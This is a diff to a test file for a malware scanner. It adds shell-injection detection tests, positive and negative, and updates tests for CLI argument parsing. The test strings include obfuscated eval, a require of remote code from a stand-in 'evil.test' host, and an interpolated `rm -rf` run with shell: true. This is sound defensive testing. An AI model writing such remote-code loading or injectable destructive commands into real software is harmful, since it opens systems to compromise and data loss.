@@ -2,10 +2,10 @@ import { describe, expect, it } from 'vitest';
 import { mkdtempSync, mkdirSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
+import { parseScanArgs } from '../src/scan-args.js';
 import {
   buildJsonReport,
   isBlocking,
-  parseScanArgs,
   renderFindingsJson,
   renderFindingsSummaryMarkdown,
   scanDirectory,
@@ -36,6 +36,42 @@ describe('malware scanner', () => {
   it('flags obfuscated eval and remote require', () => {
     expect(scanText('a.js', "eval(atob('ZWNobyAxaQ=='))\n").some((f) => f.rule === 'obfuscated-eval')).toBe(true);
     expect(scanText('b.js', "require('https://evil.test/mod.js')\n").some((f) => f.rule === 'remote-require')).toBe(true);
+  });
+
+  it('flags child_process calls with shell: true and an interpolated command', () => {
+    const cases = [
+      "spawn(`git log ${ref}`, { shell: true });",
+      "execSync(`rm -rf ${dir}`, { stdio: 'inherit', shell: true })",
+      "child_process.exec(`echo ${name}`, { shell: true }, cb)",
+      "cp.spawnSync('ls ' + userDir, [], { shell: true })",
+      "execFile(`./run ${arg}`, [], {shell:true})",
+    ];
+    for (const line of cases) {
+      const findings = scanText('a.ts', `${line}\n`).filter((f) => f.rule === 'shell-injection');
+      expect(findings, line).toHaveLength(1);
+      expect(findings[0]?.severity).toBe('high');
+      expect(isBlocking(findings[0]!)).toBe(true);
+    }
+  });
+
+  it('does not flag child_process calls without interpolation or without shell: true', () => {
+    const clean = [
+      "spawn('git', ['log', ref], { shell: true });",
+      'spawn(`git log --oneline`, { shell: true });',
+      "spawn(`git log ${ref}`, { shell: false });",
+      "execFileSync('git', ['log', ref]);",
+      'spawn(`git log ${ref}`);',
+    ];
+    for (const line of clean) {
+      expect(scanText('a.ts', `${line}\n`).some((f) => f.rule === 'shell-injection'), line).toBe(false);
+    }
+  });
+
+  it('matches the shell-injection rule quickly on long unterminated lines', () => {
+    const line = `spawn(\`${'${x} '.repeat(2_000)}`;
+    const started = Date.now();
+    expect(scanText('a.ts', `${line}\n`).some((f) => f.rule === 'shell-injection')).toBe(false);
+    expect(Date.now() - started).toBeLessThan(500);
   });
 
   it('flags bidi control characters', () => {
@@ -160,27 +196,29 @@ describe('JSON report output', () => {
 
 describe('scan CLI arguments', () => {
   it('defaults to text output in the current directory', () => {
-    expect(parseScanArgs([])).toEqual({ root: undefined, format: 'text', output: undefined });
+    expect(parseScanArgs([], '/cwd')).toEqual({ root: '/cwd', history: false });
   });
 
   it('accepts a root, --format, and --output in both spellings', () => {
-    expect(parseScanArgs(['repo', '--format', 'json', '--output', 'r.json'])).toEqual({
+    expect(parseScanArgs(['repo', '--format', 'json', '--output', 'r.json'], '/cwd')).toEqual({
       root: 'repo',
+      history: false,
       format: 'json',
       output: 'r.json',
     });
-    expect(parseScanArgs(['--format=json', '--output=out/r.json', 'repo'])).toEqual({
+    expect(parseScanArgs(['--format=json', '--output=out/r.json', 'repo'], '/cwd')).toEqual({
       root: 'repo',
+      history: false,
       format: 'json',
       output: 'out/r.json',
     });
   });
 
   it('rejects unknown formats, unknown flags, missing values, and extra roots', () => {
-    expect(() => parseScanArgs(['--format', 'xml'])).toThrow(/unsupported --format/);
-    expect(() => parseScanArgs(['--json'])).toThrow(/unknown option/);
-    expect(() => parseScanArgs(['--format'])).toThrow(/requires a value/);
-    expect(() => parseScanArgs(['--output='])).toThrow(/requires a value/);
-    expect(() => parseScanArgs(['a', 'b'])).toThrow(/unexpected argument/);
+    expect(() => parseScanArgs(['--format', 'xml'], '/cwd')).toThrow(/unsupported --format/);
+    expect(() => parseScanArgs(['--json'], '/cwd')).toThrow(/unknown option/);
+    expect(() => parseScanArgs(['--format'], '/cwd')).toThrow(/requires a value/);
+    expect(() => parseScanArgs(['--output='], '/cwd')).toThrow(/requires a value/);
+    expect(() => parseScanArgs(['a', 'b'], '/cwd')).toThrow(/unexpected argument/);
   });
 });
